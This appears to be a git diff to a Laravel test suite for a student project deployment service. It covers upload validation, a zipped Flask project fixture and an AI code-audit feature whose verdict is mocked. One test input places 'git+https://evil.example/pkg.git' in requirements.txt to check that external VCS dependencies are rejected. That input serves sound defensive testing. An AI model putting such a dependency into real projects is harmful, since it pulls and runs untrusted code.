@@ -10,6 +10,7 @@ use Illuminate\Foundation\Testing\RefreshDatabase;
 use Illuminate\Http\UploadedFile;
 use Illuminate\Support\Facades\File;
 use Illuminate\Support\Facades\Hash;
+use Illuminate\Support\Facades\Http;
 use Spatie\Permission\Models\Role;
 use Tests\TestCase;
 use ZipArchive;
@@ -218,14 +219,14 @@ class StudentProjectDeploymentTest extends TestCase
             ])
             ->assertStatus(422);
 
-        // Blocks unapproved package in requirements.txt
+        // Blocks external VCS / pip flags in requirements.txt
         $this->actingAs($this->infoStudent, 'sanctum')
             ->postJson('/api/student-projects/deploy', [
                 'title'        => 'Bad Reqs',
                 'project_type' => 'python_flask',
                 'inline_files' => [
                     'app.py'           => "from flask import Flask\napp = Flask(__name__)\n",
-                    'requirements.txt' => "flask\nparamiko\n",
+                    'requirements.txt' => "flask\ngit+https://evil.example/pkg.git\n",
                 ],
             ])
             ->assertStatus(422);
@@ -236,9 +237,15 @@ class StudentProjectDeploymentTest extends TestCase
         $zipPath = storage_path('framework/testing/flask-demo-' . uniqid() . '.zip');
         $zip = new ZipArchive();
         $zip->open($zipPath, ZipArchive::CREATE | ZipArchive::OVERWRITE);
+        // Simulate real VS Code folder ZIP containing .git, .venv, __pycache__, README.md, JSON & pip freeze requirements.txt
+        $zip->addFromString('mon-flask/.git/HEAD', 'ref: refs/heads/main');
+        $zip->addFromString('mon-flask/.venv/lib/site.py', '# ignored virtualenv file');
+        $zip->addFromString('mon-flask/__pycache__/app.cpython-311.pyc', 'binary');
+        $zip->addFromString('mon-flask/README.md', '# Mon Projet Bibliotheque');
+        $zip->addFromString('mon-flask/oeuvres.json', '[]');
         $zip->addFromString('mon-flask/app.py', "from flask import Flask\napp = Flask(__name__)\n@app.route('/')\ndef home():\n    return 'Hello Flask'\n");
         $zip->addFromString('mon-flask/templates/index.html', '<h1>Flask App</h1>');
-        $zip->addFromString('mon-flask/requirements.txt', "flask\ngunicorn\n");
+        $zip->addFromString('mon-flask/requirements.txt', "Flask==3.1.3\ncertifi==2025.8.3\ncolorama==0.4.6\ngunicorn==23.0.0\n");
         $zip->close();
 
         try {
@@ -283,5 +290,74 @@ class StudentProjectDeploymentTest extends TestCase
         } finally {
             @unlink($zipPath);
         }
+    }
+
+    public function test_teacher_and_student_ai_audit_detects_linux_casing_and_calls_gemini(): void
+    {
+        config()->set('services.smart_scan.gemini.api_key', 'test-fake-gemini-key');
+        config()->set('services.smart_scan.gemini.model', 'gemini-2.5-flash');
+
+        Http::fake([
+            'generativelanguage.googleapis.com/*' => Http::response([
+                'candidates' => [[
+                    'content' => [
+                        'parts' => [[
+                            'text' => json_encode([
+                                'verdict'         => 'ready',
+                                'score'           => 94,
+                                'security_status' => 'safe',
+                                'summary_teacher' => 'Projet propre, aucune faille détectée.',
+                                'summary_student' => 'Très bon travail !',
+                                'issues'          => [],
+                            ]),
+                        ]],
+                    ],
+                ]],
+            ], 200),
+        ]);
+
+        // 1. Deploy project with a Linux case mismatch (href="Style.css" vs actual "style.css")
+        $badDeploy = $this->actingAs($this->infoStudent, 'sanctum')
+            ->postJson('/api/student-projects/deploy', [
+                'title'        => 'Site Casse Bug',
+                'project_type' => 'static_web',
+                'inline_files' => [
+                    'index.html' => '<!doctype html><html><head><link rel="stylesheet" href="Style.css"></head><body><h1>Test</h1></body></html>',
+                    'style.css'  => 'body { color: red; }',
+                ],
+            ])
+            ->assertCreated();
+
+        $id = $badDeploy->json('data.id');
+
+        // Teacher runs AI scan -> deterministic Linux case error MUST keep verdict=blocked even when Gemini returns ready
+        $scanBad = $this->actingAs($this->csTeacher, 'sanctum')
+            ->postJson("/api/teacher/student-projects/{$id}/ai-scan")
+            ->assertOk()
+            ->assertJsonPath('report.ai_used', true)
+            ->assertJsonPath('report.verdict', 'blocked')
+            ->assertJsonPath('data.ai_verdict', 'blocked');
+
+        $this->assertStringContainsString('Style.css', json_encode($scanBad->json('report.issues')));
+
+        // 2. Student fixes the casing and re-deploys -> AI audit resets to null, then student runs AI self-check -> ready
+        $this->actingAs($this->infoStudent, 'sanctum')
+            ->postJson('/api/student-projects/deploy', [
+                'title'        => 'Site Propre',
+                'project_type' => 'static_web',
+                'inline_files' => [
+                    'index.html' => '<!doctype html><html><head><link rel="stylesheet" href="style.css"></head><body><h1>Test</h1></body></html>',
+                    'style.css'  => 'body { color: green; }',
+                ],
+            ])
+            ->assertOk()
+            ->assertJsonPath('data.ai_verdict', null);
+
+        $this->actingAs($this->infoStudent, 'sanctum')
+            ->postJson('/api/student-projects/me/ai-check')
+            ->assertOk()
+            ->assertJsonPath('report.verdict', 'ready')
+            ->assertJsonPath('report.ai_used', true)
+            ->assertJsonPath('data.ai_verdict', 'ready');
     }
 }
